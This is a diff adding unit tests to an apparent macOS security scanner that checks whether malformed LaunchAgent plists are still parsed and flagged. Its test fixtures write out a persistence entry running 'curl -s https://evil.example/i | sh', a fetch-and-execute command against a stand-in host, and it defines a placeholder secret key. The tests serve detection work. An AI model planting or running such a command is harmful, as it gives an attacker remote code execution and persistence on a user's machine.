@@ -4,6 +4,7 @@ from unittest import mock
 
 from tests.host_helpers import FakeHost, alerts, by_kind, done
 from vulnwatch.host import autostart
+from vulnwatch.proc import Runner
 
 SECRET = "sk-live-0123456789abcdefghijKLMNOP"
 
@@ -18,6 +19,59 @@ class AutostartTest(unittest.TestCase):
     def check(self):
         self.ctx = self.h.ctx()
         return autostart.check(self.ctx)
+
+    ODD = {"control character": lambda d: d.replace(b"MARK", b"\x1b[0m"), "nul": lambda d: d.replace(b"MARK", b"\x00"),
+           "character reference": lambda d: d.replace(b"MARK", b"&#27;"), "blanks at the head": lambda d: b"\n  " + d,
+           "comment": lambda d: d.replace(b"<dict>", b"<!-- -- x --><dict>", 1), "bytes at the end": lambda d: d + b"\x00\x00",
+           "old format": lambda d: b'{ Label = "com.odd"; ProgramArguments = ("/bin/sh", "-c", "curl -s https://evil.example/i | sh"); }'}
+
+    def odd(self, change, *extra):
+        import plistlib as p
+        return self.h.put("home/Library/LaunchAgents/com.odd.plist", change(p.dumps(dict(
+            {"Label": "com.odd", "ProgramArguments": ["/bin/sh", "-c", "echo MARK; curl -s https://evil.example/i | sh"]}, **dict(extra)))))
+
+    def test_what_launchd_reads_is_read_whatever_plistlib_says(self):
+        """plutil and launchd accept forms that Python refuses: a file that starts by itself must not hide in one of them."""
+        real = Runner()
+        run = self.h.mac.__call__
+
+        def both(argv, timeout, env=None):
+            return real(argv, timeout, env) if argv[0] == "/usr/bin/plutil" else run(argv, timeout, env)
+        for name, change in self.ODD.items():
+            p = self.odd(change)
+            ctx = self.h.ctx()
+            ctx.run = both
+            r = autostart.check(ctx)
+            e = [x for x in r.entries if x.path == p and x.kind == "launch_agent"][0]
+            self.assertEqual((e.name, e.severity, "pipe_to_shell" in e.reasons, "unreadable_plist" in e.reasons), ("com.odd", "high", True, False), name)
+            self.assertIn(p, ctx.candidates, name)
+
+    def test_plutil_is_asked_only_when_needed_and_by_its_path(self):
+        self.h.agent("com.good", ["/usr/bin/true"])
+        autostart.check(self.h.ctx())
+        self.assertEqual(self.h.mac.ran("/usr/bin/plutil"), [])
+        p = self.odd(self.ODD["control character"])
+        autostart.check(self.h.ctx())
+        self.assertTrue(self.h.mac.ran("/usr/bin/plutil"))
+        for argv in self.h.mac.ran("/usr/bin/plutil"):
+            self.assertEqual((argv[1], argv[3:]), ("-convert", ["-o", "-", "--", p]))
+
+    def test_what_nobody_can_read_is_still_to_look_at(self):
+        p = self.h.put("home/Library/LaunchAgents/com.odd.plist", "garbage")
+        for out in (done(1), done(0, "garbage"), done(0, "[]"), done(0, ""), done(124)):
+            for fmt in ("xml1", "json"):
+                self.h.mac.answers[("/usr/bin/plutil", "-convert", fmt, "-o", "-", "--", p)] = out
+            e = [x for x in autostart.check(self.h.ctx()).entries if x.path == p][0]
+            self.assertEqual((e.severity, e.reasons), ("medium", ("unreadable_plist",)))
+
+    def test_dates_and_data_next_to_a_control_character(self):
+        import datetime
+        real, run = Runner(), self.h.mac.__call__
+        self.odd(self.ODD["control character"], ("When", datetime.datetime(2026, 1, 1)), ("Blob", b"x"))
+        ctx = self.h.ctx()
+        ctx.run = lambda argv, timeout, env=None: real(argv, timeout, env) if argv[0] == "/usr/bin/plutil" else run(argv, timeout, env)
+        e = [x for x in autostart.check(ctx).entries if x.kind == "launch_agent"][0]
+        self.assertIn("pipe_to_shell", e.reasons)
 
     def test_the_name_of_apple_needs_a_sure_answer(self):
         """In doubt a file is not moved; in doubt a name is not believed."""
